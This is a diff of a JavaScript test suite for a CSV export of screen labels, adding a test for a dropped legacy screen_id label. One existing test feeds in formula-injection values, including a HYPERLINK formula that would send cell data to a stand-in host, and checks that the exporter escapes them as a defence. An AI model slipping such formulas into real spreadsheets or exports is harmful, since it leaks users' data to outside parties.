@@ -18,7 +18,7 @@ describe('the download', () => {
       screen('scr_2', 'Till\nfront', { note: ' two\r\nlines ', store: '0142' }),
       screen('scr_3', 'Plain', {}),
     ];
-    const csv = labelsCsv(screens);
+    const { text: csv } = labelsCsv(screens);
     expect(csv.split('\r\n')[0]).toBe('screen_id,name,note,region,store');
     const back = read(csv);
     expect(back.columns).toEqual(['screen_id', 'name', 'note', 'region', 'store']);
@@ -31,7 +31,7 @@ describe('the download', () => {
 
   it('writes no cell a spreadsheet would run as a formula, and reads each back as it was (review of #612)', () => {
     const labels = { link: '=HYPERLINK("https://x.test/?"&A1,"open")', sum: '+SUM(1)', at: '@x', minus: '-2+3', quote: "'kept", plain: 'north' };
-    const csv = labelsCsv([screen('scr_1', '=1+1', labels)]);
+    const { text: csv } = labelsCsv([screen('scr_1', '=1+1', labels)]);
     const [header, row] = csv.split('\r\n');
     expect(header).toBe('screen_id,name,at,link,minus,plain,quote,sum');
     expect(row).toBe(`scr_1,'=1+1,'@x,"'=HYPERLINK(""https://x.test/?""&A1,""open"")",'-2+3,north,''kept,'+SUM(1)`);
@@ -40,10 +40,19 @@ describe('the download', () => {
     expect(read("screen_id,note\nscr_1,'tis\n").rows).toEqual([['scr_1', "'tis"]]);
   });
 
+  it('leaves out a screen_id label set before #802, and counts the screens that have one', () => {
+    const screens = [screen('scr_1', 'Shop', { screen_id: '0142', region: 'north' }), screen('scr_2', 'Till', { region: 'south' })];
+    const { text, leftOut } = labelsCsv(screens);
+    expect(leftOut).toBe(1);
+    const back = read(text);
+    expect(back.columns).toEqual(['screen_id', 'name', 'region']);
+    expect(importPlan(back, screens, 'merge')).toEqual({ changes: [], problems: [], skipped: [] });
+  });
+
   it("reads back a large fleet's download: 1,000 screens with 31 keys (review of #612)", () => {
     const keys = Array.from({ length: 31 }, (_, k) => `key-${String(k).padStart(2, '0')}`);
     const screens = Array.from({ length: 1000 }, (_, i) => screen(`scr_${i}`, `Screen ${i}`, Object.fromEntries(keys.map((k) => [k, `v${i}`]))));
-    const back = read(labelsCsv(screens));
+    const back = read(labelsCsv(screens).text);
     expect(back.columns).toHaveLength(33);
     expect(back.rows).toHaveLength(1000);
     expect(importPlan(back, screens, 'replace')).toEqual({ changes: [], problems: [], skipped: [] });
